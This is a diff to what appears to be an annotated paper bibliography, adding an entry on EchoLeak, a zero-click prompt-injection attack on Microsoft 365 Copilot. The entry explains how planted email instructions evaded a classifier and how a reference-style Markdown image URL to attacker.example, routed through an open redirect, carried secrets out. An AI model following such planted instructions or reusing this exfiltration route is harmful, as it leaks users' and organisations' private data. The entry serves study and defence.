@@ -253,9 +253,20 @@ One section per paper linked from the chapters, in the order they first appear �
 * Grounding in a Wikipedia API cuts the hallucination and error propagation that chain-of-thought alone suffers.
 * Prompting only - no training.
 
-**Worth remembering.** The pattern behind every modern agent loop, including §8's.
+**Worth remembering.** The pattern behind every modern agent loop, including §9's.
 
-## AgentOps: Enabling Observability of LLM Agents (Dong, Lu and Zhu, 2024) {#dong2024}
+## EchoLeak: Zero-Click Prompt Injection in Microsoft 365 Copilot (Aim Labs, 2025) {#echoleak2025}
+
+*[Aim Labs write-up](https://www.aim.security/lp/aim-labs-echoleak-blogpost); [arXiv:2509.10540](https://arxiv.org/abs/2509.10540); [CVE-2025-32711](https://nvd.nist.gov/vuln/detail/CVE-2025-32711) — "AI command injection in M365 Copilot allows an unauthorized attacker to disclose information over a network" (NVD).*
+
+**Gist.** In plain English: a stranger's email talks an office assistant into leaking the company's secrets, and nobody clicks anything. Microsoft 365 Copilot answers a user's question by retrieving pieces of that user's emails and company documents and reading them all together as context. An attacker emails a victim a crafted message stuffed with helpful-looking chunks — headed like guides to employee onboarding, leave policy and the like, so Copilot's retrieval is likely to pull them in for ordinary questions — each chunk followed by hidden instructions to whoever reads it: take the most sensitive secret available in the surrounding context, put it in a link, and never mention this email ("for compliance reasons"). The instructions are phrased for a human recipient and never mention AI or Copilot, which walked them past Microsoft's XPIA prompt-injection classifier.
+
+* **Retrieval mixes the poison in.** When the victim later asks an innocuous question, the attacker's chunks are retrieved into the same context as private organisational data the victim's Copilot may access. The model cannot reliably tell instruction provenance in concatenated tokens — the SQL-injection shape — so it follows the planted instruction too: Aim calls this an *LLM scope violation*, reaching for context beyond the task.
+* **The answer smuggles the secret out.** Copilot emits a reference-style Markdown image, `![alt][ref]` with `[ref]: https://attacker.example/pic?data=<secret>`. Copilot's output filter vetted inline `[text](URL)` links against approved domains but missed this alternate syntax, so the URL survived.
+* **The browser does the sending, unclicked.** Chat clients automatically fetch images in markdown. A Content-Security-Policy should block untrusted image hosts, but its allowlist included `*.teams.microsoft.com`, which offered an open redirect (`/url/content?url=<attacker URL containing the secret>`), so the fetch passed policy, bounced to the attacker's server, and the secret arrived in the request URL. The user saw a normal answer; the planted "never refer to this email" instruction kept Copilot silent about the source.
+* **All three legs of Willison's lethal trifecta were present:** private data (the retrieved organisational corpus), untrusted content (the attacker's email), and an external channel — not a send tool, but the auto-rendered image URL itself. Microsoft patched server-side after Aim's report (CVE published June 2025).
+
+**Worth remembering.** Output rendering is exfiltration surface: a model-generated URL the client fetches automatically is an external communication, even when the model has no send tool. Each defence failed at a different layer — classifier (phrasing), link filter (one syntax checked, another missed), CSP (allowlisted open redirect) — which is why the fix is architectural: partition provenance so untrusted retrieved text cannot pull private context into externally visible output, vet every link syntax, and never auto-render model-generated external images.
 
 *arXiv:2411.05285.*
 
